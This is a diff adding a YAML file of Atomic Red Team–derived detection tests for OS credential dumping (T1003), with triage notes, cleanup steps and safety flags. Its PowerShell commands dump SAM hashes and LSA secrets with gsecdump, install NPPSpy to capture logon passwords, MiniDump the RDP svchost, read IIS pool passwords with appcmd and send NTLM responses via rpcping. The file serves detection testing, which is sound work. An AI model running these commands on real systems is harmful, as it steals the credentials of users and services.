@@ -1,0 +1,370 @@
+attack_technique: T1003
+display_name: OS Credential Dumping
+tactics:
+  - credential-access
+description: |
+  Adversaries dump credentials from the operating system and the software on it: password hashes and LSA secrets (gsecdump), cleartext passwords captured at logon by a malicious network provider (NPPSpy), process memory of services that handle logons (svchost hosting RDP), configuration stores (IIS application pools) and NTLM challenge responses sent to an attacker's server.
+
+  Credential output and dumps are never stored in reports; dump files go to admin-only folders and are deleted afterwards.
+defenses:
+  - Credential Guard and LSA protection.
+  - Alerting on new network providers and on process dumps through comsvcs.dll.
+tests:
+  - id: 3ba2a34c-3451-4fc1-9ef8-4ef9545cb6ba
+    name: Credentials dumped with gsecdump
+    description: Runs gsecdump -a, which dumps SAM password hashes, LSA secrets and stored wireless keys. Output is
+      not stored in reports.
+    source:
+      type: art
+      art_guid: 96345bfc-8ae7-4b6a-80b7-223200f24ef9
+      art_name: Gsecdump
+      changes: gsecdump comes from the hash-pinned manifest with the SHA-256 ART itself checks; output is never stored;
+        gsecdump dates from 2010 and may crash or be blocked on current Windows; success checks hashes were printed.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: gsecdump
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{tool:gsecdump}" -a 2>&1 | Out-String
+        Write-Output $out
+        if ($out -notmatch ":\d+:[0-9a-fA-F]{32}") { exit 1 }
+        exit 0
+    success_criteria: gsecdump prints password hashes.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7).
+      false_positives: IIS administrators use appcmd; support staff open the Credential Manager dialog. Dumping tools,
+        new network providers and svchost dumps are rarely legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
+
+  - id: 6b7a76af-3289-4a85-945d-53fe6b04063d
+    name: NPPSpy registered as a network provider to capture logon passwords
+    description: Copies NPPSpy.dll to System32 and registers it as a network provider, so Windows hands it the cleartext
+      password of every interactive logon (written to C:\NPPSpy.txt).
+    source:
+      type: art
+      art_guid: 9e2173c0-ba26-4cdf-b0ed-8c54b27e3ad6
+      art_name: Credential Dumping with NPPSpy
+      changes: NPPSpy comes from the hash-pinned manifest at the commit ART uses; ProviderOrder is saved and put back
+        exactly by the runner (ART strips ',NPPSpy' with a regex); the NPPSpy key and DLL must not exist beforehand;
+        no logon happens during the test, so no password is captured unless someone logs on before cleanup; cleanup
+        removes the DLL, the key and C:\NPPSpy.txt and is verified; success checks the provider is registered.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: nppspy
+      - check: if ((Test-Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy") -or (Test-Path "C:\Windows\System32\NPPSPY.dll"))
+          { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No NPPSpy network provider or DLL exists
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        value: ProviderOrder
+    execute:
+      shell: powershell
+      command: |
+        Copy-Item "#{tool:nppspy}" -Destination "C:\Windows\System32\NPPSPY.dll"
+        $o = Get-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order" -Name ProviderOrder
+        Set-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order" -Name ProviderOrder -Value ($o.ProviderOrder + ",NPPSpy")
+        New-Item -Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy\NetworkProvider" -Force | Out-Null
+        New-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy\NetworkProvider" -Name Class -Value 2 -PropertyType DWord -Force | Out-Null
+        New-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy\NetworkProvider" -Name Name -Value NPPSpy -Force | Out-Null
+        New-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy\NetworkProvider" -Name ProviderPath -PropertyType ExpandString -Value "%SystemRoot%\System32\NPPSPY.dll" -Force | Out-Null
+        $n = (Get-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order").ProviderOrder
+        if ($n -notmatch ",NPPSpy$" -or -not (Test-Path "C:\Windows\System32\NPPSPY.dll")) { exit 1 }
+        Write-Output "NPPSpy is registered; a logon now would write the password to C:\NPPSpy.txt"
+        exit 0
+    success_criteria: NPPSpy is registered as a network provider.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "C:\Windows\System32\NPPSPY.dll" -Force -ErrorAction SilentlyContinue
+        Remove-Item "C:\NPPSpy.txt" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "HKLM:\SYSTEM\CurrentControlSet\Services\NPPSpy") -or (Test-Path "C:\Windows\System32\NPPSPY.dll")
+        -or (Test-Path "C:\NPPSpy.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7). A ProviderOrder change adding an unknown provider is high fidelity; check
+        ProviderPath of every entry.
+      false_positives: Very rare outside VPN and storage client installs.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
+      - https://github.com/gtworek/PSBits/tree/master/PasswordStealing/NPPSpy
+
+  - id: efb90fa4-da71-4e7d-8b6e-ac4235ca5eca
+    name: svchost hosting Remote Desktop dumped with comsvcs.dll
+    description: Dumps the svchost.exe process that holds an established RDP connection (or hosts TermService) with
+      comsvcs.dll MiniDump, because it can hold the cleartext credentials of RDP users.
+    source:
+      type: art
+      art_guid: d400090a-d8ca-4be0-982e-c70598a23de9
+      art_name: Dump svchost.exe to gather RDP credentials
+      changes: Picks the process holding an RDP connection, then the TermService host, and only then the first svchost.exe
+        as ART does; the dump goes to a folder only administrators can read and is deleted in cleanup, which is verified;
+        success checks a dump was written.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:ProgramData\SimTest-T1003"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        icacls $d /inheritance:r /grant:r "*S-1-5-32-544:(OI)(CI)F" "*S-1-5-18:(OI)(CI)F" | Out-Null
+        $ps = Get-NetTCPConnection -LocalPort 3389 -State Established -ErrorAction Ignore
+        if ($ps) { $id = $ps[0].OwningProcess }
+        elseif (($s = Get-CimInstance Win32_Service -Filter "Name='TermService'") -and $s.ProcessId) { $id = $s.ProcessId }
+        else { $id = (Get-Process svchost)[0].Id }
+        Write-Output "Dumping PID $id"
+        & "$env:SystemRoot\System32\rundll32.exe" "$env:SystemRoot\System32\comsvcs.dll", MiniDump $id "$d\svchost-exe.dmp" full
+        Start-Sleep -Seconds 3
+        if (-not (Test-Path "$d\svchost-exe.dmp")) { Write-Error "dump not created (blocked?)"; exit 1 }
+        exit 0
+    success_criteria: A memory dump of the svchost process exists.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:ProgramData\SimTest-T1003" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:ProgramData\SimTest-T1003")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7). rundll32 comsvcs.dll MiniDump against any process is high fidelity.
+      false_positives: Very rare.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
+
+  - id: 62e10800-a567-43c3-9226-dd14d6581d64
+    name: IIS application pool passwords read with appcmd list apppool /text:*
+    description: Lists every IIS application pool with all attributes in text form, which shows the cleartext passwords
+      of custom application pool identities. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 6c7a4fd3-5b0b-4b30-a93e-39411b25d889
+      art_name: Retrieve Microsoft IIS Service Account Credentials Using AppCmd (using list)
+      changes: Skipped where IIS is not installed (ART checks Get-WindowsFeature, which exists only on Windows Server);
+        output is never stored; success checks appcmd answered.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "$env:SystemRoot\System32\inetsrv\appcmd.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: IIS is installed (appcmd.exe exists)
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        C:\Windows\System32\inetsrv\appcmd.exe list apppool /@t:*
+        C:\Windows\System32\inetsrv\appcmd.exe list apppool /@text:*
+        C:\Windows\System32\inetsrv\appcmd.exe list apppool /text:*
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: appcmd lists the application pools with their attributes.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7). appcmd with /text:* or /@t:* reveals processModel.password.
+      false_positives: IIS administrators use appcmd; support staff open the Credential Manager dialog. Dumping tools,
+        new network providers and svchost dumps are rarely legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
+
+  - id: 22d6d170-c501-41d9-a7af-debcb989986a
+    name: IIS application pool passwords read with appcmd list apppool /config
+    description: Prints the configuration of every IIS application pool, which includes the cleartext passwords of
+      custom identities. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 42510244-5019-48fa-a0e5-66c3b76e6049
+      art_name: Retrieve Microsoft IIS Service Account Credentials Using AppCmd (using config)
+      changes: Skipped where IIS is not installed; output is never stored; success checks appcmd answered.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "$env:SystemRoot\System32\inetsrv\appcmd.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: IIS is installed (appcmd.exe exists)
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        C:\Windows\System32\inetsrv\appcmd.exe list apppool /config
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: appcmd prints the application pool configuration.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7).
+      false_positives: IIS administrators use appcmd; support staff open the Credential Manager dialog. Dumping tools,
+        new network providers and svchost dumps are rarely legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
+
+  - id: 546b1b3a-4e94-4f78-b781-1adc2f3e1f50
+    name: Stored credentials dialog opened with rundll32 keymgr,KRShowKeyMgr
+    description: Opens the Stored User Names and Passwords dialog through rundll32 keymgr,KRShowKeyMgr, which also
+      lets a user back up all saved credentials to a file.
+    source:
+      type: art
+      art_guid: 84113186-ed3c-4d0d-8a3c-8980c86c1f4a
+      art_name: Dump Credential Manager using keymgr.dll and rundll32.exe
+      changes: The dialog is closed after five seconds instead of waiting for someone to close it; only the rundll32
+        process the test started is stopped; success checks the dialog process was running.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $p = Start-Process -FilePath "$env:SystemRoot\System32\rundll32.exe" -ArgumentList "keymgr,KRShowKeyMgr" -PassThru
+        Set-Content -Path "$env:TEMP\simtest-T1003-keymgr.pid" -Value $p.Id
+        Start-Sleep -Seconds 5
+        $alive = -not $p.HasExited
+        if ($alive) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue }
+        if (-not $alive) { exit 1 }
+        exit 0
+    success_criteria: The Credential Manager dialog process runs.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-T1003-keymgr.pid"
+        if (Test-Path $f) {
+          $id = [int](Get-Content $f -Raw).Trim()
+          $p = Get-CimInstance Win32_Process -Filter "ProcessId=$id" -ErrorAction SilentlyContinue
+          if ($p -and $p.CommandLine -match "keymgr") { Stop-Process -Id $id -Force -ErrorAction SilentlyContinue }
+          Remove-Item $f -Force
+        }
+      verify: if (Test-Path "$env:TEMP\simtest-T1003-keymgr.pid") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7). rundll32.exe with keymgr,KRShowKeyMgr on its command line.
+      false_positives: Rare; users normally open Credential Manager from Control Panel.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
+
+  - id: a705ce87-fdb0-4405-8304-56b01a1f7015
+    name: NTLM authentication sent with rpcping
+    description: Runs rpcping with NTLM authentication against a server and port, which makes Windows send the user's
+      NTLM challenge response there. With the default 127.0.0.1 nothing leaves the host; point server_ip at a lab
+      listener (for example Responder) to see a hash captured.
+    source:
+      type: art
+      art_guid: 0b207037-813c-4444-ac3f-b597cf280a67
+      art_name: Send NTLM Hash with RPC Test Connection
+      changes: Success checks rpcping ran (it fails to connect when nothing is listening, which is expected); the
+        exit code is reported.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      server_ip:
+        description: Server to authenticate to.
+        type: string
+        default: 127.0.0.1
+      custom_port:
+        description: Port to connect to.
+        type: string
+        default: '1234'
+    execute:
+      shell: powershell
+      command: |
+        $p = Start-Process -FilePath rpcping.exe -ArgumentList "-s #{server_ip} -e #{custom_port} -a privacy -u NTLM" -NoNewWindow -Wait -PassThru
+        if ($null -eq $p) { exit 1 }
+        Write-Output "rpcping exited with $($p.ExitCode)"
+        exit 0
+    success_criteria: rpcping runs and attempts NTLM authentication.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential dumping tools and techniques in process telemetry (gsecdump, rundll32 comsvcs.dll MiniDump,
+        appcmd list apppool with /text or /config, rundll32 keymgr,KRShowKeyMgr, rpcping -u NTLM); handles opened
+        to lsass.exe or svchost.exe hosting TermService (Sysmon 10); new network providers under HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        and DLLs they load (Sysmon 13, 7). NTLM authentication (4624/4648, logon type 3) to unusual hosts or ports.
+      false_positives: Rare; rpcping is a diagnostic tool.
+    references:
+      - https://attack.mitre.org/techniques/T1003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003/T1003.yaml
